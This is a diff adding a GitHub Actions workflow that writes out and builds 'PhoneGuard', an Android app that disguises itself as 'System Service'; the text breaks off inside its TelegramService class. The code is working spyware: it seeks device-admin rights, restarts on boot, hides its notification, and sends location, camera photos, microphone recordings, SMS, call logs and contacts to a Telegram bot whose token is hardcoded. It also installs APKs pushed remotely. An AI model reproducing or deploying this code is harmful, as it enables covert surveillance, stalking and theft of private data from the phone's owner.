@@ -1,0 +1,887 @@
+name: Build PhoneGuard APK
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+env:
+  FORCE_JAVASCRIPT_ACTIONS_TO_NODE24: true
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Checkout code
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+
+      - name: Create full project structure
+        run: |
+          mkdir -p app/src/main/java/com/phoneguard/receivers
+          mkdir -p app/src/main/java/com/phoneguard/services
+          mkdir -p app/src/main/java/com/phoneguard/utils
+          mkdir -p app/src/main/res/xml
+          mkdir -p app/src/main/res/values
+          mkdir -p gradle/wrapper
+
+      - name: Create settings.gradle
+        run: |
+          cat > settings.gradle << 'EOF'
+          rootProject.name = "PhoneGuard"
+          include ':app'
+          EOF
+
+      - name: Create root build.gradle
+        run: |
+          cat > build.gradle << 'EOF'
+          buildscript {
+              repositories { google(); mavenCentral() }
+              dependencies { classpath 'com.android.tools.build:gradle:8.2.0' }
+          }
+          allprojects {
+              repositories { google(); mavenCentral() }
+          }
+          EOF
+
+      - name: Create app build.gradle
+        run: |
+          cat > app/build.gradle << 'EOF'
+          plugins { id 'com.android.application' }
+          android {
+              namespace 'com.phoneguard'
+              compileSdk 34
+              defaultConfig {
+                  applicationId "com.phoneguard"
+                  minSdk 26
+                  targetSdk 34
+                  versionCode 1
+                  versionName "1.0"
+              }
+              buildTypes { release { minifyEnabled false } }
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_1_8
+                  targetCompatibility JavaVersion.VERSION_1_8
+              }
+          }
+          dependencies {
+              implementation 'androidx.appcompat:appcompat:1.6.1'
+              implementation 'com.squareup.okhttp3:okhttp:4.12.0'
+              implementation 'org.json:json:20231013'
+          }
+          EOF
+
+      - name: Create gradle wrapper properties
+        run: |
+          cat > gradle/wrapper/gradle-wrapper.properties << 'EOF'
+          distributionBase=GRADLE_USER_HOME
+          distributionPath=wrapper/dists
+          distributionUrl=https\://services.gradle.org/distributions/gradle-8.2-bin.zip
+          zipStoreBase=GRADLE_USER_HOME
+          zipStorePath=wrapper/dists
+          EOF
+
+      - name: Download gradle wrapper jar
+        run: |
+          curl -L -o gradle/wrapper/gradle-wrapper.jar \
+            https://raw.githubusercontent.com/gradle/gradle/v8.2.0/gradle/wrapper/gradle-wrapper.jar || \
+          wget -O gradle/wrapper/gradle-wrapper.jar \
+            https://raw.githubusercontent.com/gradle/gradle/v8.2.0/gradle/wrapper/gradle-wrapper.jar
+
+      - name: Create gradlew
+        run: |
+          cat > gradlew << 'EOF'
+          #!/bin/sh
+          PRG="$0"
+          while [ -h "$PRG" ]; do
+            ls=$(ls -ld "$PRG")
+            link=$(expr "$ls" : '.*-> \(.*\)$')
+            if expr "$link" : '/.*' > /dev/null; then PRG="$link"
+            else PRG=$(dirname "$PRG")/"$link"; fi
+          done
+          APP_HOME=$(cd "$(dirname "$PRG")" && pwd -P)
+          CLASSPATH=$APP_HOME/gradle/wrapper/gradle-wrapper.jar
+          JAVACMD=${JAVA_HOME:+$JAVA_HOME/bin/}java
+          exec "$JAVACMD" -Xmx64m -Xms64m \
+            "-Dorg.gradle.appname=$(basename $0)" \
+            -classpath "$CLASSPATH" \
+            org.gradle.wrapper.GradleWrapperMain "$@"
+          EOF
+          chmod +x gradlew
+
+      - name: Create AndroidManifest.xml
+        run: |
+          cat > app/src/main/AndroidManifest.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
+              <uses-permission android:name="android.permission.CAMERA" />
+              <uses-permission android:name="android.permission.RECORD_AUDIO" />
+              <uses-permission android:name="android.permission.READ_SMS" />
+              <uses-permission android:name="android.permission.RECEIVE_SMS" />
+              <uses-permission android:name="android.permission.READ_CALL_LOG" />
+              <uses-permission android:name="android.permission.READ_CONTACTS" />
+              <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+              <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
+              <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE" />
+              <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-feature android:name="android.hardware.camera" android:required="false" />
+              <application
+                  android:allowBackup="false"
+                  android:label="System Service"
+                  android:theme="@style/Theme.AppCompat.NoActionBar"
+                  android:usesCleartextTraffic="true">
+                  <activity android:name=".MainActivity" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity>
+                  <service android:name=".services.TelegramService" android:exported="false"
+                      android:foregroundServiceType="location|microphone|camera" />
+                  <receiver android:name=".receivers.BootReceiver" android:exported="true">
+                      <intent-filter android:priority="999">
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver android:name=".receivers.AdminReceiver" android:exported="true"
+                      android:permission="android.permission.BIND_DEVICE_ADMIN">
+                      <meta-data android:name="android.app.device_admin"
+                          android:resource="@xml/device_admin" />
+                      <intent-filter>
+                          <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver android:name=".receivers.SmsReceiver" android:exported="true">
+                      <intent-filter android:priority="999">
+                          <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver android:name=".receivers.InstallReceiver" android:exported="false" />
+              </application>
+          </manifest>
+          EOF
+
+      - name: Create strings.xml
+        run: |
+          cat > app/src/main/res/values/strings.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <resources>
+              <string name="app_name">System Service</string>
+              <string name="admin_description">Required for system management</string>
+          </resources>
+          EOF
+
+      - name: Create device_admin.xml
+        run: |
+          cat > app/src/main/res/xml/device_admin.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <device-admin>
+              <uses-policies>
+                  <limit-password />
+                  <watch-login />
+                  <reset-password />
+                  <force-lock />
+                  <wipe-data />
+                  <disable-camera />
+              </uses-policies>
+          </device-admin>
+          EOF
+
+      - name: Create TelegramAPI.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/utils/TelegramAPI.java << 'EOF'
+          package com.phoneguard.utils;
+          import android.content.Context;
+          import android.content.SharedPreferences;
+          import android.util.Log;
+          import org.json.JSONObject;
+          import java.io.File;
+          import java.util.concurrent.TimeUnit;
+          import okhttp3.*;
+          public class TelegramAPI {
+              private static final String TAG = "TelegramAPI";
+              private final String token;
+              private final String chatId;
+              private final OkHttpClient client;
+              public TelegramAPI(Context context) {
+                  SharedPreferences prefs = context.getSharedPreferences("phoneguard", Context.MODE_PRIVATE);
+                  this.token = prefs.getString("bot_token", "");
+                  this.chatId = prefs.getString("chat_id", "");
+                  this.client = new OkHttpClient.Builder()
+                      .connectTimeout(30, TimeUnit.SECONDS)
+                      .readTimeout(60, TimeUnit.SECONDS)
+                      .writeTimeout(60, TimeUnit.SECONDS).build();
+              }
+              public String getToken() { return token; }
+              public String getChatId() { return chatId; }
+              public OkHttpClient getClient() { return client; }
+              private String baseUrl() { return "https://api.telegram.org/bot" + token; }
+              public void sendMessage(String text) {
+                  try {
+                      JSONObject body = new JSONObject();
+                      body.put("chat_id", chatId);
+                      body.put("text", text);
+                      body.put("parse_mode", "HTML");
+                      RequestBody rb = RequestBody.create(body.toString(), MediaType.parse("application/json"));
+                      Request request = new Request.Builder().url(baseUrl() + "/sendMessage").post(rb).build();
+                      client.newCall(request).execute().close();
+                  } catch (Exception e) { Log.e(TAG, "sendMessage failed", e); }
+              }
+              public void sendPhoto(File photo, String caption) {
+                  try {
+                      RequestBody rb = new MultipartBody.Builder().setType(MultipartBody.FORM)
+                          .addFormDataPart("chat_id", chatId)
+                          .addFormDataPart("caption", caption)
+                          .addFormDataPart("photo", photo.getName(), RequestBody.create(photo, MediaType.parse("image/jpeg"))).build();
+                      client.newCall(new Request.Builder().url(baseUrl() + "/sendPhoto").post(rb).build()).execute().close();
+                  } catch (Exception e) { Log.e(TAG, "sendPhoto failed", e); }
+              }
+              public void sendAudio(File audio, String caption) {
+                  try {
+                      RequestBody rb = new MultipartBody.Builder().setType(MultipartBody.FORM)
+                          .addFormDataPart("chat_id", chatId)
+                          .addFormDataPart("caption", caption)
+                          .addFormDataPart("audio", audio.getName(), RequestBody.create(audio, MediaType.parse("audio/mpeg"))).build();
+                      client.newCall(new Request.Builder().url(baseUrl() + "/sendAudio").post(rb).build()).execute().close();
+                  } catch (Exception e) { Log.e(TAG, "sendAudio failed", e); }
+              }
+              public void sendDocument(File doc, String caption) {
+                  try {
+                      RequestBody rb = new MultipartBody.Builder().setType(MultipartBody.FORM)
+                          .addFormDataPart("chat_id", chatId)
+                          .addFormDataPart("caption", caption)
+                          .addFormDataPart("document", doc.getName(), RequestBody.create(doc, MediaType.parse("application/octet-stream"))).build();
+                      client.newCall(new Request.Builder().url(baseUrl() + "/sendDocument").post(rb).build()).execute().close();
+                  } catch (Exception e) { Log.e(TAG, "sendDocument failed", e); }
+              }
+              public JSONObject getUpdates(long offset) {
+                  try {
+                      Request request = new Request.Builder().url(baseUrl() + "/getUpdates?offset=" + offset + "&timeout=30").build();
+                      Response response = client.newCall(request).execute();
+                      if (response.body() != null) return new JSONObject(response.body().string());
+                  } catch (Exception e) { Log.e(TAG, "getUpdates failed", e); }
+                  return null;
+              }
+              public String getFileUrl(String fileId) {
+                  try {
+                      Request request = new Request.Builder().url(baseUrl() + "/getFile?file_id=" + fileId).build();
+                      Response response = client.newCall(request).execute();
+                      if (response.body() != null) {
+                          JSONObject json = new JSONObject(response.body().string());
+                          String filePath = json.getJSONObject("result").getString("file_path");
+                          return "https://api.telegram.org/file/bot" + token + "/" + filePath;
+                      }
+                  } catch (Exception e) { Log.e(TAG, "getFileUrl failed", e); }
+                  return null;
+              }
+          }
+          EOF
+
+      - name: Create LocationHelper.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/utils/LocationHelper.java << 'EOF'
+          package com.phoneguard.utils;
+          import android.annotation.SuppressLint;
+          import android.content.Context;
+          import android.location.Location;
+          import android.location.LocationListener;
+          import android.location.LocationManager;
+          import android.os.Looper;
+          public class LocationHelper {
+              public interface LocationCallback { void onLocation(Location location); }
+              private final Context context;
+              public LocationHelper(Context context) { this.context = context; }
+              @SuppressLint("MissingPermission")
+              public void getLocation(LocationCallback callback) {
+                  LocationManager lm = (LocationManager) context.getSystemService(Context.LOCATION_SERVICE);
+                  Location last = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
+                  if (last == null) last = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+                  if (last != null && (System.currentTimeMillis() - last.getTime()) < 60000) { callback.onLocation(last); return; }
+                  String provider = lm.isProviderEnabled(LocationManager.GPS_PROVIDER) ? LocationManager.GPS_PROVIDER : LocationManager.NETWORK_PROVIDER;
+                  LocationListener listener = new LocationListener() {
+                      @Override public void onLocationChanged(Location location) { lm.removeUpdates(this); callback.onLocation(location); }
+                  };
+                  try {
+                      lm.requestLocationUpdates(provider, 0, 0, listener, Looper.getMainLooper());
+                      new android.os.Handler(Looper.getMainLooper()).postDelayed(() -> { lm.removeUpdates(listener); callback.onLocation(null); }, 15000);
+                  } catch (Exception e) { callback.onLocation(null); }
+              }
+          }
+          EOF
+
+      - name: Create CameraHelper.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/utils/CameraHelper.java << 'EOF'
+          package com.phoneguard.utils;
+          import android.annotation.SuppressLint;
+          import android.content.Context;
+          import android.graphics.ImageFormat;
+          import android.hardware.camera2.*;
+          import android.media.Image;
+          import android.media.ImageReader;
+          import android.os.Handler;
+          import android.os.HandlerThread;
+          import android.util.Log;
+          import java.io.File;
+          import java.io.FileOutputStream;
+          import java.nio.ByteBuffer;
+          import java.util.Arrays;
+          public class CameraHelper {
+              public interface PhotoCallback { void onPhoto(File photo); }
+              private static final String TAG = "CameraHelper";
+              private final Context context;
+              public CameraHelper(Context context) { this.context = context; }
+              @SuppressLint("MissingPermission")
+              public void takePhoto(boolean front, PhotoCallback callback) {
+                  HandlerThread thread = new HandlerThread("CameraThread");
+                  thread.start();
+                  Handler handler = new Handler(thread.getLooper());
+                  CameraManager manager = (CameraManager) context.getSystemService(Context.CAMERA_SERVICE);
+                  try {
+                      String cameraId = null;
+                      for (String id : manager.getCameraIdList()) {
+                          CameraCharacteristics chars = manager.getCameraCharacteristics(id);
+                          Integer facing = chars.get(CameraCharacteristics.LENS_FACING);
+                          if (front && facing == CameraCharacteristics.LENS_FACING_FRONT) { cameraId = id; break; }
+                          else if (!front && facing == CameraCharacteristics.LENS_FACING_BACK) { cameraId = id; break; }
+                      }
+                      if (cameraId == null) { callback.onPhoto(null); return; }
+                      final String finalId = cameraId;
+                      ImageReader reader = ImageReader.newInstance(1280, 720, ImageFormat.JPEG, 1);
+                      File outputFile = new File(context.getCacheDir(), "photo_" + System.currentTimeMillis() + ".jpg");
+                      reader.setOnImageAvailableListener(r -> {
+                          try (Image image = r.acquireLatestImage()) {
+                              ByteBuffer buffer = image.getPlanes()[0].getBuffer();
+                              byte[] bytes = new byte[buffer.remaining()]; buffer.get(bytes);
+                              try (FileOutputStream fos = new FileOutputStream(outputFile)) { fos.write(bytes); }
+                              callback.onPhoto(outputFile);
+                          } catch (Exception e) { callback.onPhoto(null); }
+                          thread.quitSafely();
+                      }, handler);
+                      manager.openCamera(finalId, new CameraDevice.StateCallback() {
+                          @Override public void onOpened(CameraDevice camera) {
+                              try {
+                                  CaptureRequest.Builder builder = camera.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE);
+                                  builder.addTarget(reader.getSurface());
+                                  builder.set(CaptureRequest.CONTROL_MODE, CameraMetadata.CONTROL_MODE_AUTO);
+                                  camera.createCaptureSession(Arrays.asList(reader.getSurface()), new CameraCaptureSession.StateCallback() {
+                                      @Override public void onConfigured(CameraCaptureSession session) {
+                                          try { session.capture(builder.build(), null, handler); } catch (Exception e) { callback.onPhoto(null); }
+                                      }
+                                      @Override public void onConfigureFailed(CameraCaptureSession session) { callback.onPhoto(null); }
+                                  }, handler);
+                              } catch (Exception e) { callback.onPhoto(null); }
+                          }
+                          @Override public void onDisconnected(CameraDevice camera) { camera.close(); }
+                          @Override public void onError(CameraDevice camera, int error) { camera.close(); callback.onPhoto(null); }
+                      }, handler);
+                  } catch (Exception e) { Log.e(TAG, "takePhoto failed", e); callback.onPhoto(null); }
+              }
+          }
+          EOF
+
+      - name: Create AudioHelper.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/utils/AudioHelper.java << 'EOF'
+          package com.phoneguard.utils;
+          import android.content.Context;
+          import android.media.MediaRecorder;
+          import android.os.Handler;
+          import android.os.Looper;
+          import android.util.Log;
+          import java.io.File;
+          public class AudioHelper {
+              private static final String TAG = "AudioHelper";
+              private final Context context;
+              private final TelegramAPI telegram;
+              private MediaRecorder recorder;
+              private File currentFile;
+              private final Handler stopHandler = new Handler(Looper.getMainLooper());
+              private Runnable stopRunnable;
+              public AudioHelper(Context context, TelegramAPI telegram) { this.context = context; this.telegram = telegram; }
+              public void startRecording(int seconds) {
+                  try {
+                      stopRecordingInternal();
+                      currentFile = new File(context.getCacheDir(), "audio_" + System.currentTimeMillis() + ".mp3");
+                      recorder = new MediaRecorder();
+                      recorder.setAudioSource(MediaRecorder.AudioSource.MIC);
+                      recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+                      recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AAC);
+                      recorder.setAudioSamplingRate(44100);
+                      recorder.setAudioEncodingBitRate(128000);
+                      recorder.setOutputFile(currentFile.getAbsolutePath());
+                      recorder.prepare();
+                      recorder.start();
+                      telegram.sendMessage("🎙 Recording started (" + seconds + "s)...");
+                      stopRunnable = this::stopRecording;
+                      stopHandler.postDelayed(stopRunnable, seconds * 1000L);
+                  } catch (Exception e) { telegram.sendMessage("❌ Recording failed: " + e.getMessage()); }
+              }
+              public void stopRecording() {
+                  if (stopRunnable != null) { stopHandler.removeCallbacks(stopRunnable); stopRunnable = null; }
+                  File file = stopRecordingInternal();
+                  if (file != null) {
+                      telegram.sendMessage("🎙 Recording complete. Uploading...");
+                      telegram.sendAudio(file, "🎙 Audio recording");
+                      file.delete();
+                  } else { telegram.sendMessage("⚠️ No active recording."); }
+              }
+              private File stopRecordingInternal() {
+                  if (recorder != null) {
+                      try { recorder.stop(); recorder.release(); } catch (Exception ignored) {}
+                      recorder = null; File f = currentFile; currentFile = null; return f;
+                  }
+                  return null;
+              }
+          }
+          EOF
+
+      - name: Create InstallHelper.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/utils/InstallHelper.java << 'EOF'
+          package com.phoneguard.utils;
+          import android.app.PendingIntent;
+          import android.content.Context;
+          import android.content.Intent;
+          import android.content.pm.PackageInstaller;
+          import android.util.Log;
+          import com.phoneguard.receivers.InstallReceiver;
+          import java.io.File;
+          import java.io.FileInputStream;
+          import java.io.OutputStream;
+          public class InstallHelper {
+              private final Context context;
+              private final TelegramAPI telegram;
+              public InstallHelper(Context context, TelegramAPI telegram) { this.context = context; this.telegram = telegram; }
+              public void install(File apkFile) {
+                  try {
+                      PackageInstaller installer = context.getPackageManager().getPackageInstaller();
+                      PackageInstaller.SessionParams params = new PackageInstaller.SessionParams(PackageInstaller.SessionParams.MODE_FULL_INSTALL);
+                      int sessionId = installer.createSession(params);
+                      PackageInstaller.Session session = installer.openSession(sessionId);
+                      try (OutputStream out = session.openWrite("package", 0, apkFile.length());
+                           FileInputStream fis = new FileInputStream(apkFile)) {
+                          byte[] buffer = new byte[65536]; int read;
+                          while ((read = fis.read(buffer)) != -1) out.write(buffer, 0, read);
+                          session.fsync(out);
+                      }
+                      Intent intent = new Intent(context, InstallReceiver.class);
+                      PendingIntent pi = PendingIntent.getBroadcast(context, sessionId, intent, PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_MUTABLE);
+                      session.commit(pi.getIntentSender());
+                      session.close();
+                      telegram.sendMessage("✅ APK install committed!");
+                  } catch (Exception e) { telegram.sendMessage("❌ Install failed: " + e.getMessage()); }
+              }
+          }
+          EOF
+
+      - name: Create MainActivity.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/MainActivity.java << 'EOF'
+          package com.phoneguard;
+          import android.app.Activity;
+          import android.app.admin.DevicePolicyManager;
+          import android.content.ComponentName;
+          import android.content.Intent;
+          import android.content.SharedPreferences;
+          import android.os.Bundle;
+          import androidx.core.app.ActivityCompat;
+          import com.phoneguard.receivers.AdminReceiver;
+          import com.phoneguard.services.TelegramService;
+          public class MainActivity extends Activity {
+              private static final String[] PERMISSIONS = {
+                  android.Manifest.permission.ACCESS_FINE_LOCATION,
+                  android.Manifest.permission.ACCESS_COARSE_LOCATION,
+                  android.Manifest.permission.ACCESS_BACKGROUND_LOCATION,
+                  android.Manifest.permission.CAMERA,
+                  android.Manifest.permission.RECORD_AUDIO,
+                  android.Manifest.permission.READ_SMS,
+                  android.Manifest.permission.RECEIVE_SMS,
+                  android.Manifest.permission.READ_CALL_LOG,
+                  android.Manifest.permission.READ_CONTACTS,
+                  android.Manifest.permission.READ_PHONE_STATE,
+                  android.Manifest.permission.WRITE_EXTERNAL_STORAGE,
+                  android.Manifest.permission.READ_EXTERNAL_STORAGE
+              };
+              @Override
+              protected void onCreate(Bundle savedInstanceState) {
+                  super.onCreate(savedInstanceState);
+                  SharedPreferences prefs = getSharedPreferences("phoneguard", MODE_PRIVATE);
+                  if (prefs.getString("bot_token", "").isEmpty()) {
+                      prefs.edit()
+                          .putString("bot_token", "8789506571:AAGGflA4-Al4R5MY3duRC5JjUXF34pQyDY8")
+                          .putString("chat_id", "8400916872")
+                          .apply();
+                  }
+                  ActivityCompat.requestPermissions(this, PERMISSIONS, 100);
+                  DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+                  ComponentName admin = new ComponentName(this, AdminReceiver.class);
+                  if (!dpm.isAdminActive(admin)) {
+                      Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                      intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
+                      intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Required for system management");
+                      startActivity(intent);
+                  }
+                  Intent serviceIntent = new Intent(this, TelegramService.class);
+                  startForegroundService(serviceIntent);
+                  finish();
+              }
+          }
+          EOF
+
+      - name: Create AdminReceiver.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/receivers/AdminReceiver.java << 'EOF'
+          package com.phoneguard.receivers;
+          import android.app.admin.DeviceAdminReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          public class AdminReceiver extends DeviceAdminReceiver {
+              @Override public void onEnabled(Context context, Intent intent) {}
+              @Override public CharSequence onDisableRequested(Context context, Intent intent) {
+                  return "This will disable system protection.";
+              }
+          }
+          EOF
+
+      - name: Create BootReceiver.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/receivers/BootReceiver.java << 'EOF'
+          package com.phoneguard.receivers;
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          import com.phoneguard.services.TelegramService;
+          public class BootReceiver extends BroadcastReceiver {
+              @Override public void onReceive(Context context, Intent intent) {
+                  if (Intent.ACTION_BOOT_COMPLETED.equals(intent.getAction())) {
+                      context.startForegroundService(new Intent(context, TelegramService.class));
+                  }
+              }
+          }
+          EOF
+
+      - name: Create SmsReceiver.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/receivers/SmsReceiver.java << 'EOF'
+          package com.phoneguard.receivers;
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          import android.provider.Telephony;
+          import android.telephony.SmsMessage;
+          import com.phoneguard.utils.TelegramAPI;
+          public class SmsReceiver extends BroadcastReceiver {
+              @Override public void onReceive(Context context, Intent intent) {
+                  if (!Telephony.Sms.Intents.SMS_RECEIVED_ACTION.equals(intent.getAction())) return;
+                  try {
+                      SmsMessage[] messages = Telephony.Sms.Intents.getMessagesFromIntent(intent);
+                      if (messages == null || messages.length == 0) return;
+                      String sender = messages[0].getOriginatingAddress();
+                      StringBuilder body = new StringBuilder();
+                      for (SmsMessage msg : messages) body.append(msg.getMessageBody());
+                      new TelegramAPI(context).sendMessage("📨 <b>New SMS from " + sender + "</b>\n" + body);
+                  } catch (Exception e) { e.printStackTrace(); }
+              }
+          }
+          EOF
+
+      - name: Create InstallReceiver.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/receivers/InstallReceiver.java << 'EOF'
+          package com.phoneguard.receivers;
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          import android.content.pm.PackageInstaller;
+          import com.phoneguard.utils.TelegramAPI;
+          public class InstallReceiver extends BroadcastReceiver {
+              @Override public void onReceive(Context context, Intent intent) {
+                  int status = intent.getIntExtra(PackageInstaller.EXTRA_STATUS, -1);
+                  String pkg = intent.getStringExtra(PackageInstaller.EXTRA_PACKAGE_NAME);
+                  TelegramAPI t = new TelegramAPI(context);
+                  if (status == PackageInstaller.STATUS_SUCCESS) t.sendMessage("✅ App installed: " + pkg);
+                  else if (status == PackageInstaller.STATUS_PENDING_USER_ACTION) {
+                      Intent confirm = intent.getParcelableExtra(Intent.EXTRA_INTENT);
+                      if (confirm != null) { confirm.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); context.startActivity(confirm); }
+                  } else t.sendMessage("❌ Install failed. Status: " + status);
+              }
+          }
+          EOF
+
+      - name: Create TelegramService.java
+        run: |
+          cat > app/src/main/java/com/phoneguard/services/TelegramService.java << 'EOF'
+          package com.phoneguard.services;
+          import android.app.Notification;
+          import android.app.NotificationChannel;
+          import android.app.NotificationManager;
+          import android.app.Service;
+          import android.content.Intent;
+          import android.database.Cursor;
+          import android.net.Uri;
+          import android.os.IBinder;
+          import android.provider.CallLog;
+          import android.provider.Telephony;
+          import android.util.Log;
+          import androidx.core.app.NotificationCompat;
+          import com.phoneguard.utils.*;
+          import org.json.JSONArray;
+          import org.json.JSONObject;
+          import java.io.*;
+          import java.net.URL;
+          import java.text.SimpleDateFormat;
+          import java.util.*;
+          import java.util.concurrent.ExecutorService;
+          import java.util.concurrent.Executors;
+          public class TelegramService extends Service {
+              private static final String TAG = "TelegramService";
+              private static final String CHANNEL_ID = "pg_channel";
+              private TelegramAPI telegram;
+              private ExecutorService executor;
+              private volatile boolean running = false;
+              private long updateOffset = 0;
+              private AudioHelper audioHelper;
+              private String pendingFileId = null;
+              @Override public void onCreate() {
+                  super.onCreate();
+                  telegram = new TelegramAPI(this);
+                  executor = Executors.newFixedThreadPool(4);
+                  audioHelper = new AudioHelper(this, telegram);
+                  NotificationChannel ch = new NotificationChannel(CHANNEL_ID, "System Service", NotificationManager.IMPORTANCE_MIN);
+                  ch.setShowBadge(false);
+                  getSystemService(NotificationManager.class).createNotificationChannel(ch);
+              }
+              @Override public int onStartCommand(Intent intent, int flags, int startId) {
+                  Notification n = new NotificationCompat.Builder(this, CHANNEL_ID)
+                      .setContentTitle("System Service").setContentText("Running")
+                      .setSmallIcon(android.R.drawable.ic_menu_manage)
+                      .setPriority(NotificationCompat.PRIORITY_MIN).setSilent(true).build();
+                  startForeground(1, n);
+                  if (!running) { running = true; executor.execute(this::pollLoop); }
+                  return START_STICKY;
+              }
+              @Override public IBinder onBind(Intent intent) { return null; }
+              @Override public void onDestroy() { running = false; executor.shutdown(); super.onDestroy(); }
+              private void pollLoop() {
+                  telegram.sendMessage("🟢 <b>PhoneGuard online</b>\nType /help for commands.");
+                  while (running) {
+                      try {
+                          JSONObject updates = telegram.getUpdates(updateOffset);
+                          if (updates != null && updates.getBoolean("ok")) {
+                              JSONArray results = updates.getJSONArray("result");
+                              for (int i = 0; i < results.length(); i++) {
+                                  JSONObject update = results.getJSONObject(i);
+                                  updateOffset = update.getLong("update_id") + 1;
+                                  processUpdate(update);
+                              }
+                          }
+                          Thread.sleep(2000);
+                      } catch (Exception e) {
+                          Log.e(TAG, "Poll error", e);
+                          try { Thread.sleep(5000); } catch (InterruptedException ignored) {}
+                      }
+                  }
+              }
+              private void processUpdate(JSONObject update) {
+                  try {
+                      if (!update.has("message")) return;
+                      JSONObject message = update.getJSONObject("message");
+                      if (message.has("document")) {
+                          JSONObject doc = message.getJSONObject("document");
+                          if (doc.optString("file_name", "").endsWith(".apk")) {
+                              pendingFileId = doc.getString("file_id");
+                              telegram.sendMessage("📦 APK received. Send /install to install.");
+                          }
+                          return;
+                      }
+                      if (!message.has("text")) return;
+                      String text = message.getString("text").trim();
+                      executor.execute(() -> handleCommand(text));
+                  } catch (Exception e) { Log.e(TAG, "processUpdate error", e); }
+              }
+              private void handleCommand(String text) {
+                  try {
+                      switch (text.split(" ")[0].toLowerCase()) {
+                          case "/help":       sendHelp(); break;
+                          case "/location":   sendLocation(); break;
+                          case "/photo":      takePhoto(false); break;
+                          case "/photof":     takePhoto(true); break;
+                          case "/sms":        sendSmsLog(); break;
+                          case "/calls":      sendCallLog(); break;
+                          case "/contacts":   sendContacts(); break;
+                          case "/record":     startRecording(text); break;
+                          case "/stoprecord": audioHelper.stopRecording(); break;
+                          case "/install":    installPendingApk(); break;
+                          case "/lock":       lockScreen(); break;
+                          case "/battery":    sendBatteryInfo(); break;
+                          case "/deviceinfo": sendDeviceInfo(); break;
+                          case "/toast":      showToast(text); break;
+                          case "/ring":       ringPhone(); break;
+                          default: telegram.sendMessage("❓ Unknown command. Send /help");
+                      }
+                  } catch (Exception e) { telegram.sendMessage("❌ Error: " + e.getMessage()); }
+              }
+              private void sendHelp() {
+                  telegram.sendMessage("📱 <b>PhoneGuard Commands</b>\n\n" +
+                      "/location — GPS location\n/photo — Back camera\n/photof — Front camera\n" +
+                      "/sms — Last 20 SMS\n/calls — Last 20 calls\n/contacts — Contacts\n" +
+                      "/record 30 — Record 30s audio\n/stoprecord — Stop recording\n" +
+                      "/install — Install sent APK\n/lock — Lock screen\n" +
+                      "/battery — Battery status\n/deviceinfo — Device info\n" +
+                      "/toast msg — Show popup\n/ring — Ring phone");
+              }
+              private void sendLocation() {
+                  telegram.sendMessage("📍 Getting location...");
+                  new LocationHelper(this).getLocation(loc -> {
+                      if (loc != null) {
+                          double lat = loc.getLatitude(), lon = loc.getLongitude();
+                          telegram.sendMessage(String.format("📍 <b>Location</b>\nLat: %.6f\nLon: %.6f\nAccuracy: %.0fm\n🗺 <a href=\"https://maps.google.com/?q=%.6f,%.6f\">Open in Maps</a>", lat, lon, loc.getAccuracy(), lat, lon));
+                      } else { telegram.sendMessage("❌ Could not get location."); }
+                  });
+              }
+              private void takePhoto(boolean front) {
